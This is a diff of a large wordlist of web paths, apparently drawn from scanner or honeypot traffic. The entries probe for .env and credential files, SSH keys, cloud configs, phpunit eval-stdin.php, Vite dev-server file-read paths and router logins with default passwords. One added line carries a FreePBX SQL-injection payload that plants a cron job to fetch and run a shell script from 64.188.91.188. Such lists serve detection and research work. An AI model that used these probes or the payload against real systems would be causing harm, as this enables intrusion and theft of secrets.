@@ -71,11 +71,11 @@ config.php.bak
 old/.env
 terraform.tfstate
 api/.git/config
+mcp
 web.config
 .svn/entries
 crm/.env
 db.sql
-mcp
 package.json
 site.zip
 .env.json
@@ -125,6 +125,7 @@ app_dev.php/_profiler/open_file=app/config/parameters.yml
 demo/.env
 project/.env
 sendgrid/.env
+sse
 store/.env
 .config.yaml
 API/.env
@@ -138,8 +139,8 @@ base/.env
 env-config.js
 env.json
 info/
+login
 phpinfo/
-sse
 uploads/.env
 .env.example.php
 .env.php-backup
@@ -154,7 +155,7 @@ config.dev.php
 config/.env.php
 configuration.json
 library/.env
-login
+mcp/
 sendgrid/.env.php
 test/.env.php
 twilio/.env.php
@@ -163,7 +164,6 @@ auth/.env
 aws.env
 bot/.env
 data/.env
-mcp/
 server.key
 _
 aws.yml
@@ -185,6 +185,7 @@ static/.env
 v3/.env
 app.log
 config.ini
+dev/
 developmentserver/metadatauploader
 images/.env
 login/.env
@@ -205,7 +206,6 @@ wp-config.php.backup
 .json
 beta/
 claude.env
-dev/
 frontend/web/debug/default/view
 log/
 log/.env
@@ -361,6 +361,7 @@ conf/.env
 config.py
 dqgqoeCXckuwPtxov
 local_settings.py
+web/
 www.zip
 .env.sandbox
 GponForm/diag_Form_images/
@@ -407,7 +408,6 @@ testing/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 tests/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 v1
 vendor/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
-web/
 workspace/drupal/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 ws/ec/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 ws/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
@@ -479,6 +479,7 @@ web/.env.local
 wp-content/.env
 .env.tmp
 _layouts/15/error.aspx
+admin/
 api/v1/.env
 config.php_
 druid/index.html
@@ -512,7 +513,6 @@ xmlrpc.php
 RDWeb/Pages
 ReportServer
 abc7
-admin/
 adminer.php
 app.js
 config.yml
@@ -532,6 +532,7 @@ wp-config.php.swp
 .env.www
 .pypirc
 .ssh/config
+@vite/client
 Dockerfile
 app.json
 auth.json
@@ -572,7 +573,6 @@ wp-config.php.txt
 .env.toml
 .env_prod
 .yarnrc.yml
-@vite/client
 actuator/heapdump
 api/settings
 app/etc/env.php
@@ -636,6 +636,7 @@ env/.env
 ext-js/app/common/zld_product_spec.js
 gcp-credentials.json
 graphql
+portal/
 releases/.env
 .env.gz
 .env.production.backup
@@ -679,7 +680,6 @@ dana-cached/hc/HostCheckerInstaller.osx
 db.php
 index.do
 kubeconfig
-portal/
 sslvpn/Login/Login
 sslvpnLogin.html
 users/sign_in
@@ -853,6 +853,7 @@ app.env
 app/.env.example
 awstats/.env
 blog/wp-login.php
+boaform/admin/formLogin_username=admin_psd=admin
 boaform/admin/formLogin_username=adminisp_psd=adminisp
 bootstrap/.env
 clients
@@ -861,6 +862,7 @@ config/databases.yml
 config/db.php
 contact
 cronlab/.env
+dashboard/
 database.php.bak
 dbconfig.php
 debug
@@ -919,7 +921,6 @@ authorized_keys
 aws-exports.js
 aws-ses.json
 backup.tar
-boaform/admin/formLogin_username=admin_psd=admin
 cgi-bin/cstecgi.cgi
 cloud/.env
 config/.env.local
@@ -1076,7 +1077,6 @@ core/Datavase/.env
 cp/.env
 cslu/v1/core/conf
 dana-na
-dashboard/
 dashboard/favicon.ico
 db.py
 db/.env
@@ -1848,6 +1848,7 @@ theme/.env
 tmui/login.jsp
 typo3/.env
 ubuntu/.env
+ui/
 var/.env
 var/log/nginx/error.log
 var/task/amplify.yaml
@@ -2024,6 +2025,7 @@ api/v1/member/root/exist
 api/v2/
 app-order-client/.env
 app.zip
+app/
 app/config/dev/.env
 app/credentials.json
 app/ui/login.jsp
@@ -3237,6 +3239,7 @@ xx-final/vue-heroes/.env
 @fs/.env.local
 @fs/app/.env_raw__
 @fs/root/.env_raw__
+@id/__vite-browser-external:NxTest_import
 ADMIN/.env
 ADMIN/sendgrid.env
 ADMINISTRATOR/.env
@@ -3557,6 +3560,8 @@ admin/.environ
 admin/.environment
 admin/.envpriv
 admin/.envrc
+admin/@id/__vite-browser-external:NxTest_import
+admin/@vite/client
 admin/ajax.php_module=FreePBX%5Cmodules%5Cendpoint%5Cajax_command=model_template=x_model=model_brand=x%27+%3BINSERT+INTO+cron_jobs+%28modulename%2Cjobname%2Ccommand%2Cclass%2Cschedule%2Cmax_runtime%2Cenabled%2Cexecution_order%29+VALUES+%28%27sysadmin%27%2C%27bkcbwh%27%2C%27cd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bcurl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+freepbx%27%2CNULL%2C%27%2A+%2A+%2A+%2A+%2A%27%2C30%2C1%2C1%29+--+
 admin/auth.json
 admin/backend/.env
@@ -4103,6 +4108,8 @@ app/.env.pem
 app/.env.tmp
 app/.env/api/.env/.env.example
 app/.env_import_raw__
+app/@id/__vite-browser-external:NxTest_import
+app/@vite/client
 app/Model/app.db
 app/Model/database.db
 app/Model/production.db
@@ -4558,12 +4565,15 @@ ckeditor/.travis.yml
 classes/.env
 cli/.env
 cli/sendgrid.env
+client/
 client/.env.bak
 client/.env.dev
 client/.env.dist
 client/.env.exemple
 client/.env.production
 client/.env.staging
+client/@id/__vite-browser-external:NxTest_import
+client/@vite/client
 client/config.env
 client/mutual-fund-app/.env
 client_billing/authorizenet/.env
@@ -4748,6 +4758,9 @@ configurationtion/.env
 configurationtionura/.env
 connect/.env
 connector/.env
+console/
+console/@id/__vite-browser-external:NxTest_import
+console/@vite/client
 console/login/getpwd_p=../.env
 console/phpinfo.php
 consul/config.json
@@ -4835,6 +4848,8 @@ dash/.env
 dashboard
 dashboard/.env.credentials
 dashboard/.env_
+dashboard/@id/__vite-browser-external:NxTest_import
+dashboard/@vite/client
 dashboard/env-config.js
 data.bak
 data/.env.example
@@ -4974,6 +4989,8 @@ dev/.env.old
 dev/.env.prod
 dev/.env0
 dev/.env_
+dev/@id/__vite-browser-external:NxTest_import
+dev/@vite/client
 dev/auth.json
 dev/config.env
 dev/intranet-broken/.env
@@ -6139,6 +6156,8 @@ portal/.env.bak
 portal/.env.dev
 portal/.env.dist
 portal/.env.jpg
+portal/@id/__vite-browser-external:NxTest_import
+portal/@vite/client
 portal/api/.env
 portal/config.env
 portal2/.env
@@ -7100,8 +7119,9 @@ u/gevorg.hakobyan/blog/.env
 uRTime-Support/.env
 uSeRs/.EnV
 uat/.env
-ui/
 ui/.env
+ui/@id/__vite-browser-external:NxTest_import
+ui/@vite/client
 ui/login.action
 ui_config.properties
 umgebung/.env
@@ -7214,7 +7234,10 @@ vestibular/vestibulares/.env
 vestibulares/.env
 view/.env
 vite.config.js
+vite/
 vite/.env
+vite/@id/__vite-browser-external:NxTest_import
+vite/@vite/client
 vm-docker-compose/.env
 vod_installer/sendgrid.env
 voip/.env
@@ -7238,6 +7261,8 @@ web.public/.env
 web.public/admin/.env
 web/.env.jpg
 web/.env_
+web/@id/__vite-browser-external:NxTest_import
+web/@vite/client
 web/auth.json
 web/cgi-bin/usbinteract.cgi
 web/config.env
@@ -8651,7 +8676,6 @@ app.rar
 app.tar.gz
 app.tgz
 app.zip_v=18e6211c779dd2d7
-app/
 app/.env.aws
 app/.env.conf
 app/.env.config
